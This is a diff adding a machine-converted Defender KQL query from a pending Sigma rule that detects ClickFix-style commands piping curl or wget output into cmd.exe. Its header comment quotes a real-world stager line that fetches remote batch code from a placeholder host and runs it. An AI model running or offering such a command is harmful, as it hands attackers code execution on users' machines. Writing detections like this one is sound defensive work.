@@ -1,0 +1,30 @@
+// PENDING: from an OPEN SigmaHQ pull request. Not reviewed or merged by SigmaHQ yet.
+// Pull request: #6735 new: Potential ClickFix Payload Fetch Via Curl Piped To Cmd
+// Pull request URL: https://github.com/SigmaHQ/sigma/pull/6735
+// Pull request author: tonyopsec
+// Change: new rule
+// Title: Potential ClickFix Payload Fetch Via Curl Piped To Cmd
+// Sigma ID: 91b1faa4-0bde-4902-91ad-14dfa57b4d6b
+// Status: experimental | Level: high
+// Author: Anthony Hansen
+// Date: 2026-12-08 | Modified: -
+// ATT&CK: execution, T1059.003, T1204.004, command-and-control, T1105
+// Description: Detects a cmd.exe command line in which the output of curl or wget is piped straight into
+//   another cmd instance, so the downloaded batch commands run without ever being written to disk.
+//   This is the stager that ClickFix / fake CAPTCHA pages copy to the victim's clipboard, for
+//   example the KongTuke command 'cmd.exe /c start "" /min cmd /k "curl http://<ip>/a | cmd &&
+//   exit"'.
+// False positives:
+//   - Unlikely
+// References:
+//   - https://malware-traffic-analysis.net/2026/01/08/index.html
+//   - https://www.hendryadrian.com/kongtuke-clickfix-loader-campaign/
+//   - https://offensys.com/blog/detecting-clickfix-move-from-win-r-to-win-x
+// Sigma rule: https://github.com/SigmaHQ/sigma/blob/0236e54b2553b06ba4596b072ac067845740a64b/rules/windows/process_creation/proc_creation_win_cmd_clickfix_curl_piped_to_cmd.yml
+// License: Detection Rule License (DRL) 1.1 - https://github.com/SigmaHQ/Detection-Rule-License
+// Converted by sigma2kql (target: microsoft_xdr, pySigma 1.5.1, pySigma-backend-kusto 1.0.1)
+// Validation: passed (Kusto.Language, Defender schema)
+// Machine-generated and not tested against real telemetry. Verify before use as a detection.
+
+DeviceProcessEvents
+| where (FolderPath endswith "\\cmd.exe" or ProcessVersionInfoOriginalFileName =~ "Cmd.Exe") and ProcessCommandLine matches regex "(?i)\\b(curl|wget)(\\.exe)?\\s[^|]{1,500}\\|\\s*\"?(%comspec%|cmd)(\\.exe)?\\b"
